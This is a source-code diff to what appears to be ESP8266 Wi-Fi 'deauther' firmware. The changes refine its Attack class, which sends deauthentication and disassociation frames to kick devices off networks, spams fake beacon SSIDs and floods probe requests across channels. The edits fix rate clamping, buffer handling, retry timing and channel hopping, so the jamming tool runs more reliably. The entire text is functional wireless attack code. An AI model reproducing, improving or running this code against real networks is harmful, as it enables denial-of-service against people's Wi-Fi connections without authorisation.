@@ -7,6 +7,12 @@
 Attack::Attack() {
     getRandomMac(mac);
 
+    deauth.time = currentTime;
+    beacon.time = currentTime;
+    probe.time  = currentTime;
+}
+
+void Attack::updateBeaconInterval() {
     if (settings::getAttackSettings().beacon_interval == INTERVAL_1S) {
         // 1s beacon interval
         beaconPacket[32] = 0xe8;
@@ -16,14 +22,13 @@ Attack::Attack() {
         beaconPacket[32] = 0x64;
         beaconPacket[33] = 0x00;
     }
-
-    deauth.time = currentTime;
-    beacon.time = currentTime;
-    probe.time  = currentTime;
 }
 
 void Attack::start() {
+    if (scan.isScanning()) scan.stop(); // radio can't scan and transmit at the same time
+
     stop();
+    updateBeaconInterval();
     prntln(A_START);
     attackTime      = currentTime;
     attackStartTime = currentTime;
@@ -33,17 +38,17 @@ void Attack::start() {
 }
 
 void Attack::start(bool beacon, bool deauth, bool deauthAll, bool probe, bool output, uint32_t timeout) {
-    Attack::beacon.active = beacon;
-    Attack::deauth.active = deauth || deauthAll;
-    Attack::deauthAll     = deauthAll;
-    Attack::probe.active  = probe;
-
     Attack::output  = output;
     Attack::timeout = timeout;
 
     // if (((beacon || probe) && ssids.count() > 0) || (deauthAll && scan.countAll() > 0) || (deauth &&
     // scan.countSelected() > 0)){
     if (beacon || probe || deauthAll || deauth) {
+        stop(); // stop first: stop() clears active flags, so set them afterwards
+        Attack::beacon.active = beacon;
+        Attack::deauth.active = deauth || deauthAll;
+        Attack::deauthAll     = deauthAll;
+        Attack::probe.active  = probe;
         start();
     } else {
         prntln(A_NO_MODE_ERROR);
@@ -72,6 +77,9 @@ void Attack::stop() {
         deauth.active        = false;
         beacon.active        = false;
         probe.active         = false;
+
+        if (settings::getAttackSettings().random_tx) setOutputPower(20.5f);
+
         prntln(A_STOP);
     }
 }
@@ -88,28 +96,40 @@ void Attack::updateCounter() {
         return;
     }
 
-    // deauth packets per second
+    // deauth packets per second (clamped: avoid underflow and 1000/maxPkts == 0)
     if (deauth.active) {
-        if (deauthAll) deauth.maxPkts = settings::getAttackSettings().deauths_per_target *
-                                        (accesspoints.count() + stations.count() * 2 - names.selected());
-        else deauth.maxPkts = settings::getAttackSettings().deauths_per_target *
-                              (accesspoints.selected() + stations.selected() * 2 + names.selected() + names.stations());
+        int32_t targets;
+
+        if (deauthAll) {
+            targets = (int32_t)accesspoints.count() + (int32_t)stations.count() * 2 - (int32_t)names.selected();
+        } else {
+            targets = (int32_t)accesspoints.selected() + (int32_t)stations.selected() * 2 +
+                      (int32_t)names.selected() + (int32_t)names.stations();
+        }
+
+        uint32_t maxPkts = (targets > 0) ? (uint32_t)targets * settings::getAttackSettings().deauths_per_target : 0;
+        deauth.maxPkts   = maxPkts > 1000 ? 1000 : (uint16_t)maxPkts;
     } else {
         deauth.maxPkts = 0;
     }
 
     // beacon packets per second
     if (beacon.active) {
-        beacon.maxPkts = ssids.count();
+        uint32_t maxPkts = ssids.count();
 
-        if (settings::getAttackSettings().beacon_interval == INTERVAL_100MS) beacon.maxPkts *= 10;
+        if (settings::getAttackSettings().beacon_interval == INTERVAL_100MS) maxPkts *= 10;
+        beacon.maxPkts = maxPkts > 1000 ? 1000 : (uint16_t)maxPkts;
     } else {
         beacon.maxPkts = 0;
     }
 
     // probe packets per second
-    if (probe.active) probe.maxPkts = ssids.count() * settings::getAttackSettings().probe_frames_per_ssid;
-    else probe.maxPkts = 0;
+    if (probe.active) {
+        uint32_t maxPkts = (uint32_t)ssids.count() * settings::getAttackSettings().probe_frames_per_ssid;
+        probe.maxPkts    = maxPkts > 1000 ? 1000 : (uint16_t)maxPkts;
+    } else {
+        probe.maxPkts = 0;
+    }
 
     // random transmission power
     if (settings::getAttackSettings().random_tx && (beacon.active || probe.active)) setOutputPower(random(21));
@@ -179,6 +199,9 @@ void Attack::update() {
 void Attack::deauthUpdate() {
     if (!deauthAll && deauth.active && (deauth.maxPkts > 0) && (deauth.packetCounter < deauth.maxPkts)) {
         if (deauth.time <= currentTime - (1000 / deauth.maxPkts)) {
+            // schedule next attempt even if sending fails, so a busy radio can't cause a tight retry loop
+            deauth.time = currentTime;
+
             // APs
             if ((apCount > 0) && (deauth.tc < apCount)) {
                 if (accesspoints.getSelected(deauth.tc)) {
@@ -209,6 +232,8 @@ void Attack::deauthUpdate() {
 void Attack::deauthAllUpdate() {
     if (deauthAll && deauth.active && (deauth.maxPkts > 0) && (deauth.packetCounter < deauth.maxPkts)) {
         if (deauth.time <= currentTime - (1000 / deauth.maxPkts)) {
+            deauth.time = currentTime;
+
             // APs
             if ((apCount > 0) && (deauth.tc < apCount)) {
                 tmpID = names.findID(accesspoints.getMac(deauth.tc));
@@ -247,7 +272,8 @@ void Attack::deauthAllUpdate() {
 void Attack::probeUpdate() {
     if (probe.active && (probe.maxPkts > 0) && (probe.packetCounter < probe.maxPkts)) {
         if (probe.time <= currentTime - (1000 / probe.maxPkts)) {
-            if (settings::getAttackSettings().attack_all_ch) setWifiChannel(probe.tc % 11, true);
+            probe.time = currentTime;
+            if (settings::getAttackSettings().attack_all_ch) setWifiChannel((probe.tc % 14) + 1, true);
             probe.tc += sendProbe(probe.tc);
 
             if (probe.tc >= ssids.count()) probe.tc = 0;
@@ -258,6 +284,7 @@ void Attack::probeUpdate() {
 void Attack::beaconUpdate() {
     if (beacon.active && (beacon.maxPkts > 0) && (beacon.packetCounter < beacon.maxPkts)) {
         if (beacon.time <= currentTime - (1000 / beacon.maxPkts)) {
+            beacon.time = currentTime;
             beacon.tc += sendBeacon(beacon.tc);
 
             if (beacon.tc >= ssids.count()) beacon.tc = 0;
@@ -288,10 +315,10 @@ bool Attack::deauthDevice(uint8_t* apMac, uint8_t* stMac, uint8_t reason, uint8_
 
     bool success = false;
 
-    // build deauth packet
+    // build deauth packet (fixed-size buffers, no VLA extension)
     packetSize = sizeof(deauthPacket);
 
-    uint8_t deauthpkt[packetSize];
+    uint8_t deauthpkt[sizeof(deauthPacket)];
 
     memcpy(deauthpkt, deauthPacket, packetSize);
 
@@ -309,7 +336,7 @@ bool Attack::deauthDevice(uint8_t* apMac, uint8_t* stMac, uint8_t reason, uint8_
     }
 
     // send disassociate frame
-    uint8_t disassocpkt[packetSize];
+    uint8_t disassocpkt[sizeof(deauthPacket)];
 
     memcpy(disassocpkt, deauthpkt, packetSize);
 
@@ -350,7 +377,7 @@ bool Attack::deauthDevice(uint8_t* apMac, uint8_t* stMac, uint8_t reason, uint8_
 }
 
 bool Attack::sendBeacon(uint8_t tc) {
-    if (settings::getAttackSettings().attack_all_ch) setWifiChannel(tc % 11, true);
+    if (settings::getAttackSettings().attack_all_ch) setWifiChannel((tc % 14) + 1, true);
     mac[5] = tc;
     return sendBeacon(mac, ssids.getName(tc).c_str(), wifi_channel, ssids.getWPA2(tc));
 }
@@ -375,9 +402,11 @@ bool Attack::sendBeacon(uint8_t* mac, const char* ssid, uint8_t ch, bool wpa2) {
 
     beaconPacket[82] = ch;
 
-    // =====
-    uint16_t tmpPacketSize = (packetSize - 32) + ssidLen;                // calc size
-    uint8_t* tmpPacket     = new uint8_t[tmpPacketSize];                 // create packet buffer
+    // fixed stack buffer: never allocate per beacon on the ESP8266 heap
+    uint16_t tmpPacketSize = (packetSize - 32) + ssidLen; // calc size
+    uint8_t  tmpPacket[sizeof(beaconPacket)];             // create packet buffer
+
+    if ((tmpPacketSize == 0) || (tmpPacketSize > sizeof(tmpPacket))) return false;
 
     memcpy(&tmpPacket[0], &beaconPacket[0], 38 + ssidLen);               // copy first half of packet into buffer
     tmpPacket[37] = ssidLen;                                             // update SSID length byte
@@ -390,26 +419,29 @@ bool Attack::sendBeacon(uint8_t* mac, const char* ssid, uint8_t ch, bool wpa2) {
         beacon.packetCounter++;
     }
 
-    delete[] tmpPacket; // free memory of allocated buffer
-
     return success;
-    // =====
 }
 
 bool Attack::sendProbe(uint8_t tc) {
-    if (settings::getAttackSettings().attack_all_ch) setWifiChannel(tc % 11, true);
+    if (settings::getAttackSettings().attack_all_ch) setWifiChannel((tc % 14) + 1, true);
     mac[5] = tc;
     return sendProbe(mac, ssids.getName(tc).c_str(), wifi_channel);
 }
 
 bool Attack::sendProbe(uint8_t* mac, const char* ssid, uint8_t ch) {
-    packetSize = sizeof(probePacket);
     int ssidLen = strlen(ssid);
 
+    if (ssidLen < 0) ssidLen = 0;
     if (ssidLen > 32) ssidLen = 32;
 
     memcpy(&probePacket[10], mac, 6);
+
+    // build a well-formed SSID IE: tag length matches the actual SSID and the
+    // supported-rates IE is moved right after it (no stale bytes from longer SSIDs)
+    probePacket[25] = (uint8_t)ssidLen;
     memcpy(&probePacket[26], ssid, ssidLen);
+    memmove(&probePacket[26 + ssidLen], &probePacket[58], 10);
+    packetSize = 26 + ssidLen + 10;
 
     if (sendPacket(probePacket, packetSize, ch, false)) {
         probe.time = currentTime;
